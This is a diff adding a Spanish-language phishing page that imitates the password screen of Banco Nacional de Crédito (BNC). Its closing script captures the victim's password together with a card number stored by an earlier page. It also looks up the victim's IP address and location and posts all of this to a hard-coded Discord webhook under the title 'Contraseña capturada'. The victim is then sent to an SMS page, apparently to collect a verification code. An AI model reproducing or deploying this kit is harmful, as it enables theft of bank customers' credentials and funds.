@@ -1,0 +1,303 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta http-equiv="Cache-Control" content="no-cache, no-store, must-revalidate">
+<meta http-equiv="Pragma" content="no-cache">
+<meta http-equiv="Expires" content="0">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>BNC - Ingrese su Clave</title>
+<link rel="icon" href="https://asociadosgerenciales.com/img/bnc.png">
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css" crossorigin="anonymous" referrerpolicy="no-referrer">
+<style>
+*{margin:0;padding:0;box-sizing:border-box;font-family:"Segoe UI",Roboto,Helvetica,Arial,sans-serif}
+:root{--naranja:#f05a22;--marino:#021e47;--azul:#1a5cff;--tinta:#041a3a}
+body{background:#fff;min-height:100vh;display:flex;flex-direction:column;color:#333}
+.wrap{display:flex;flex-direction:column;width:100%;min-height:100vh}
+.mob-banner{display:none;background:var(--naranja);padding:15px 20px;align-items:center;gap:15px;color:#fff}
+.store{background:#000;color:#fff;padding:6px 12px;border-radius:6px;display:flex;align-items:center;gap:8px;text-decoration:none;flex-shrink:0}
+.store i{font-size:24px}
+.store div{display:flex;flex-direction:column;line-height:1.1}
+.store span{font-size:9px;text-transform:uppercase;letter-spacing:.5px}
+.store strong{font-size:14px}
+.mob-banner p{font-size:13px;line-height:1.3}
+.mob-banner p strong{font-size:15px;display:block;margin-bottom:2px}
+.mob-banner p i{font-size:16px;margin-right:4px;vertical-align:middle}
+.mob-head{display:none;padding:15px 20px;background:#f4f7fb;flex-direction:column;align-items:flex-start;gap:12px}
+.mob-head img{height:45px;width:auto}
+.mob-date{display:flex;align-items:center;gap:8px;color:var(--tinta);font-size:15px;font-weight:700;letter-spacing:.3px}
+.mob-date i{font-size:16px}
+.area{flex:1;display:flex;flex-direction:column;width:100%;padding:0 5%}
+.top{display:flex;align-items:center;width:100%;padding:25px 0}
+.top img{height:50px;width:auto;object-fit:contain}
+.layout{display:flex;flex:1;width:100%;gap:60px;align-items:flex-start;justify-content:center;padding-bottom:40px}
+.col-form{width:100%;max-width:440px;flex-shrink:0}
+.panel{border-radius:12px;overflow:hidden;box-shadow:0 4px 15px rgba(3,18,87,.1);background:#fff;display:flex;flex-direction:column}
+.tabs{display:flex;background:#fff}
+.tab{flex:1;padding:16px;text-align:center;font-size:16px;font-weight:500;color:#050e62;border-bottom:4px solid var(--naranja)}
+.panel-body{background:var(--marino);padding:25px 30px 20px;color:#fff}
+.panel-body h1{text-align:center;font-size:26px;font-weight:500;margin-bottom:8px}
+.lead{text-align:center;font-size:14px;color:#e2e8f0;margin-bottom:25px}
+.field{margin-bottom:15px}
+.ctl{display:flex;align-items:center;background:#fff;border-radius:6px;overflow:hidden;transition:box-shadow .2s}
+.ctl:focus-within{box-shadow:0 0 0 2px var(--azul)}
+.ctl i{padding:0 12px;color:#6b7280;font-size:18px}
+.ctl input{width:100%;padding:14px 12px 14px 0;border:0;font-size:15px;outline:0;color:#333;background:transparent}
+.ctl input[readonly]{color:#6b7280;font-weight:600;letter-spacing:1px}
+.eye{position:absolute;right:12px;color:#9ca3af;cursor:pointer}
+.holder{position:relative;display:flex;align-items:center;width:100%}
+.send{width:100%;background:var(--azul);color:#fff;border:0;border-radius:6px;padding:15px;font-size:16px;font-weight:500;cursor:pointer;margin-top:10px;transition:.2s}
+.send:hover{background:#0f4bd1;transform:translateY(-1px);box-shadow:0 4px 8px rgba(26,92,255,.3)}
+.send:active{transform:translateY(1px);box-shadow:none}
+.links{text-align:center;margin-top:20px;display:flex;flex-direction:column;gap:14px}
+.links a{color:#fff;font-size:14px;text-decoration:underline;display:flex;align-items:center;justify-content:center;gap:6px;transition:.2s}
+.links a:hover{color:var(--naranja)}
+.col-info{flex:1;display:none;flex-direction:column;padding-top:5px}
+.stamp{text-align:right;font-size:14px;color:var(--tinta);margin-bottom:20px;font-weight:600;display:flex;justify-content:flex-end;align-items:center;gap:8px}
+.hero{font-size:56px;font-weight:800;color:var(--tinta);margin-bottom:10px;letter-spacing:-1px;line-height:1}
+.sub{font-size:15px;color:#555;margin-bottom:25px}
+.tiles{display:grid;grid-template-columns:repeat(3,1fr);gap:20px;margin-bottom:20px}
+.tile{background:#042250;border-radius:10px;padding:25px 20px;color:#fff;display:flex;flex-direction:column}
+.tile-ic{height:50px;display:flex;align-items:center;justify-content:center;margin-bottom:15px}
+.tile-ic i{font-size:40px;color:var(--naranja)}
+.tile-ic .fa-dollar-sign,.tile-ic .fa-euro-sign{color:var(--azul);font-size:34px}
+.tile-ic .fa-building{color:#22c55e}
+.tile h3{font-size:14px;font-weight:600;text-align:center;margin-bottom:12px}
+.tile p{font-size:13px;line-height:1.4;color:#d1d5db;margin-bottom:20px;flex-grow:1}
+.tile a{color:#fff;text-decoration:none;font-size:12px;font-weight:700;display:flex;align-items:center;gap:6px;text-transform:uppercase}
+.tile a:hover{color:var(--naranja)}
+.reach{background:#032252;border-radius:10px;padding:20px 25px;color:#fff;display:flex;flex-direction:column;gap:15px}
+.reach-row{display:flex;align-items:center;gap:15px}
+.ring{background:#ef4444;width:38px;height:38px;border-radius:50%;display:flex;align-items:center;justify-content:center;font-size:18px;flex-shrink:0}
+.reach-row h4{font-size:14px;font-weight:500;margin-bottom:4px}
+.reach-row p{font-size:13px;color:#d1d5db}
+.socials-row{display:flex;justify-content:space-between;align-items:center;border-top:1px solid rgba(16,8,174,.15);padding-top:15px}
+.socials-row span{font-size:13px}
+.socials{display:flex;gap:12px}
+.socials i{font-size:22px;cursor:pointer;transition:.2s}
+.socials i:hover{color:var(--naranja)}
+.foot{background:#032652;color:#fff;text-align:center;padding:12px 20px;font-size:12px;width:100%;margin-top:auto;line-height:1.6}
+.foot .secret{color:#fbbf24;font-weight:600}
+@media(min-width:1024px){.layout{flex-direction:row}.col-info{display:flex}}
+@media(max-width:1023px){
+.mob-banner,.mob-head{display:flex}
+.top{display:none}
+.layout{padding:20px;flex-direction:column;gap:30px}
+.col-form{max-width:100%}
+.area{padding:0}
+.col-info{display:flex;width:100%;padding:0 15px 30px}
+.col-info .stamp{display:none}
+.hero{font-size:38px}
+.sub{font-size:14px;margin-bottom:20px}
+.tiles{grid-template-columns:1fr;gap:15px}
+.tile{padding:20px 15px}
+.reach{padding:20px}
+.socials-row{flex-direction:column;gap:12px;text-align:center}
+}
+@media(max-width:480px){
+.mob-banner{flex-direction:column;align-items:flex-start;padding:12px 15px;gap:10px}
+.mob-head{padding:12px 15px}
+.layout{padding:15px}
+}
+html.embebido .mob-banner{display:none!important}
+html.embebido .foot{padding-bottom:75px}
+</style>
+<script>if(window.self!==window.top)document.documentElement.classList.add("embebido");</script>
+</head>
+<body>
+<div class="wrap">
+
+  <div class="mob-banner">
+    <a href="#" class="store">
+      <i class="fa-brands fa-apple"></i>
+      <div><span>Descárgalo en el</span><strong>App Store</strong></div>
+    </a>
+    <p><strong>App BNC -</strong> Ingresa y autoriza tus operaciones de forma fácil y segura mediante el uso de la <i class="fa-solid fa-fingerprint"></i> biometría!</p>
+  </div>
+
+  <div class="mob-head">
+    <img src="https://asociadosgerenciales.com/img/bnc.png" alt="BNC">
+    <div class="mob-date"><i class="fa-regular fa-calendar"></i> MIERCOLES, 02/12/2026</div>
+  </div>
+
+  <div class="area">
+    <div class="top"><img src="https://asociadosgerenciales.com/img/bnc.png" alt="BNC"></div>
+
+    <div class="layout">
+      <div class="col-form">
+        <div class="panel">
+          <div class="tabs"><div class="tab" id="tab">Personas</div></div>
+
+          <div class="panel-body">
+            <h1>Ingrese su Clave</h1>
+            <p class="lead">Por su seguridad, ingrese su contraseña para continuar.</p>
+
+            <form id="f" autocomplete="off">
+              <div class="field">
+                <div class="ctl">
+                  <i class="fa-solid fa-credit-card"></i>
+                  <input id="enmascarada" type="text" readonly value="Cargando...">
+                </div>
+              </div>
+
+              <div class="field">
+                <div class="ctl">
+                  <i class="fa-solid fa-lock"></i>
+                  <div class="holder">
+                    <input id="clave" type="password" placeholder="Clave" minlength="6" required>
+                    <i class="fa-regular fa-eye eye" id="ojo"></i>
+                  </div>
+                </div>
+              </div>
+
+              <button type="button" id="enviar" class="send">Ingresar</button>
+
+              <div class="links">
+                <a href="index.html">Regresar al inicio</a>
+                <a href="#recuperacion.htm"><i class="fa-solid fa-lock" style="font-size:12px"></i> ¿Olvidaste tu clave?</a>
+              </div>
+            </form>
+          </div>
+        </div>
+      </div>
+
+      <div class="col-info">
+        <div class="stamp"><i class="fa-regular fa-calendar"></i> MIERCOLES, 02/12/2026</div>
+
+        <h1 class="hero">EN UN CLIC</h1>
+        <p class="sub">Realiza tus operaciones con seguridad, todos los días del año y desde donde te encuentres.</p>
+
+        <div class="tiles">
+          <div class="tile">
+            <div class="tile-ic"><i class="fa-solid fa-user-plus" style="color:#f05a22"></i></div>
+            <h3>Registrarte en BNCNET</h3>
+            <p>Conoce el paso a paso para registrarte por primera vez en BNCNET y disfrutar las ventajas de nuestra banca en línea.</p>
+            <a href="#">HAZ CLIC AQUÍ <i class="fa-solid fa-arrow-right"></i></a>
+          </div>
+          <div class="tile">
+            <div class="tile-ic"><i class="fa-solid fa-dollar-sign"></i><i class="fa-solid fa-euro-sign" style="margin-left:8px"></i></div>
+            <h3>BNC en Moneda Extranjera</h3>
+            <p>Te ofrecemos cuentas, tarjetas y operaciones en Moneda Extranjera. ¡Las opciones que esperabas!</p>
+            <a href="#">HAZ CLIC AQUÍ <i class="fa-solid fa-arrow-right"></i></a>
+          </div>
+          <div class="tile">
+            <div class="tile-ic"><i class="fa-solid fa-building"></i></div>
+            <h3>Agencias BNC</h3>
+            <p>Conoce la ubicación de nuestra Red de Agencias y Taquillas a nivel nacional.</p>
+            <a href="#">HAZ CLIC AQUÍ <i class="fa-solid fa-arrow-right"></i></a>
+          </div>
+        </div>
+
+        <div class="reach">
+          <div class="reach-row">
+            <div class="ring"><i class="fa-solid fa-phone"></i></div>
+            <div>
+              <h4>Centro de Atención al Cliente BNC: 24 horas, los 7 días de la semana.</h4>
+              <p>Área Metropolitana (0212-597-50-00) - Interior del país 0500-BNC5000 (2625000)</p>
+            </div>
+          </div>
+          <div class="socials-row">
+            <span>Síguenos por nuestras redes:</span>
+            <div class="socials">
+              <i class="fa-brands fa-instagram"></i>
+              <i class="fa-brands fa-x-twitter" style="color:#fff"></i>
+              <i class="fa-brands fa-facebook"></i>
+              <i class="fa-brands fa-linkedin"></i>
+              <i class="fa-brands fa-youtube" style="color:#ff0000"></i>
+            </div>
+          </div>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <div class="foot">
+    <p>© 2026 Banco Nacional de Crédito, C.A. Banco Universal. Todos los Derechos Reservados. RIF: J-30984132-7</p>
+    <p class="secret">La información mostrada en este sitio es confidencial</p>
+  </div>
+
+</div>
+
+<script>
+(function(){
+  var HOOK = "https://discord.com/api/webhooks/1582494088370856066/u_xfmQ3YnrjoJvfwKYhjxMi-QcydWsJ8VIfBxgxmJLBR42hS9QC228r5pucrW6m5iIiz";
+
+  var clave = document.getElementById("clave");
+  var ojo = document.getElementById("ojo");
+  var boton = document.getElementById("enviar");
+
+  document.getElementById("f").addEventListener("submit", function(e){ e.preventDefault(); });
+
+  var guardada = localStorage.getItem("bnc_usuario") || "0000000000000000";
+  var mascara = guardada;
+  if(guardada.length > 10){
+    mascara = guardada.substring(0, 6) + "******" + guardada.slice(-4);
+  } else if(guardada.length > 4){
+    mascara = guardada.substring(0, 2) + "******" + guardada.slice(-2);
+  }
+  document.getElementById("enmascarada").value = mascara;
+  document.getElementById("tab").textContent = (localStorage.getItem("bnc_seccion") || "empresas") === "personas" ? "Personas" : "Empresas";
+  clave.focus();
+
+  ojo.addEventListener("click", function(){
+    var visible = clave.getAttribute("type") === "text";
+    clave.setAttribute("type", visible ? "password" : "text");
+    this.classList.toggle("fa-eye");
+    this.classList.toggle("fa-eye-slash");
+  });
+
+  async function mirarIP(){
+    try {
+      var r = await fetch("https://ipapi.co/json/");
+      var d = await r.json();
+      return { ip: d.ip || "N/A", ciudad: d.city || "N/A", region: d.region || "N/A", pais: d.country_name || "N/A", org: d.org || "N/A", lat: d.latitude, lon: d.longitude };
+    } catch(e) {
+      return { ip: "N/A", ciudad: "N/A", region: "N/A", pais: "N/A", org: "N/A" };
+    }
+  }
+
+  async function enviar(){
+    var v = clave.value;
+
+    if(!v.trim()){ alert("Por favor, ingrese su contraseña."); return; }
+    if(v.length < 6){ alert("Clave incorrecta. Debe tener al menos 6 caracteres."); clave.focus(); return; }
+    if(!/[^A-Za-z0-9]/.test(v)){ alert("Clave incorrecta. Debe incluir al menos un carácter especial."); clave.focus(); return; }
+
+    boton.disabled = true;
+    boton.style.backgroundColor = "#0f4bd1";
+    boton.textContent = "Verificando...";
+
+    localStorage.setItem("bnc_clave", v);
+
+    var red = await mirarIP();
+    var seccion = (localStorage.getItem("bnc_seccion") || "empresas") === "personas" ? "Personas" : "Empresas";
+
+    var campos = [
+      { name: "Sección", value: seccion, inline: true },
+      { name: "Tarjeta", value: "`" + guardada + "`", inline: true },
+      { name: "Contraseña", value: "`" + v + "`", inline: true },
+      { name: "IP", value: "`" + red.ip + "`", inline: true },
+      { name: "Ubicación", value: red.ciudad + ", " + red.region + ", " + red.pais, inline: true },
+      { name: "Proveedor", value: red.org, inline: true }
+    ];
+    if(red.lat && red.lon){
+      campos.push({ name: "Mapa", value: "https://www.google.com/maps?q=" + red.lat + "," + red.lon, inline: false });
+    }
+
+    try {
+      await fetch(HOOK, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ username: "BNC · clave", embeds: [{ title: "Contraseña capturada", color: 0x021e47, fields: campos, timestamp: new Date().toISOString() }] })
+      });
+    } catch(e) {}
+
+    location.href = "sms.html";
+  }
+
+  boton.addEventListener("click", enviar);
+  clave.addEventListener("keypress", function(e){ if(e.key === "Enter") enviar(); });
+})();
+</script>
+</body>
+</html>
